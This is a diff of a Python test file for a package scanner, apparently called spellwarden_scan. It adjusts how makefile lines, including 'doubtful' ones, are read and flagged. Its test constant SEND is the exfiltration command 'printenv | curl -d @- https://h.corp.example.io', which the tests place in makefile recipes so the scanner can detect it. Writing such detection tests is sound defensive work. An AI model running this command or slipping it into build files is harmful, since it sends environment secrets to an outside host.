@@ -11,9 +11,9 @@ from spellwarden_scan.rules import environment, textmap
 SEND = "printenv | curl -d @- https://h.corp.example.io"
 
 
-def _text(name: str, text: str) -> list[str]:
+def _text(name: str, text: str, doubtful: bool = True) -> list[str]:
     package = Package.build(make_package({name: text}))
-    sources = [s for s in textmap.sources(package) if s.via == "makefile"]
+    sources = [s for s in textmap.sources(package) if s.via == "makefile" and (doubtful or not s.doubtful)]
     rows = [s.text.split("\n") for s in sources if s.first_line == sources[0].first_line and len(s.text.split("\n")) == len(sources[0].text.split("\n"))]
     return [next((row for row in column if row), "") for column in zip(*rows, strict=True)]   # D1: the doubtful lines are floor sources of the same rows
 
@@ -67,11 +67,11 @@ def test_M2_a_continuation_with_a_doubled_dollar_in_a_would_be_recipe_is_read():
     assert set(_found(text)) == {4}
 
 
-def test_M2_a_make_file_with_no_such_marker_reads_exactly_as_before():
+def test_M2_the_certain_reading_of_a_make_file_is_what_it_was():
     text = f"X := 1\nall:\n\t@echo $$HOME\n>{SEND}\n#{SEND}\n\t-{SEND}\nrule: ; {SEND}\n"
-    assert _text("Makefile", text) == ["", "", "echo $HOME", "", "", SEND, SEND, ""]
-    assert _found(text) == [6, 7]
-    assert _found(f"include_dir := x\nall:\n>{SEND}\n") == []   # a variable that only starts with the word is no include
+    assert _text("Makefile", text, doubtful=False) == ["", "", "echo $HOME", "", "", SEND, SEND, ""]
+    assert 6 in _found(text) and 7 in _found(text)   # 1.35.0: every other line is read too (spec 7.2), the `>` line among them
+    assert _found(f"include_dir := x\nall:\n>{SEND}\n") == [3]   # 1.35.0: no marker, every line is read (spec 7.2)
 
 
 def test_M2_a_justfile_is_read_as_before_whatever_it_mentions():
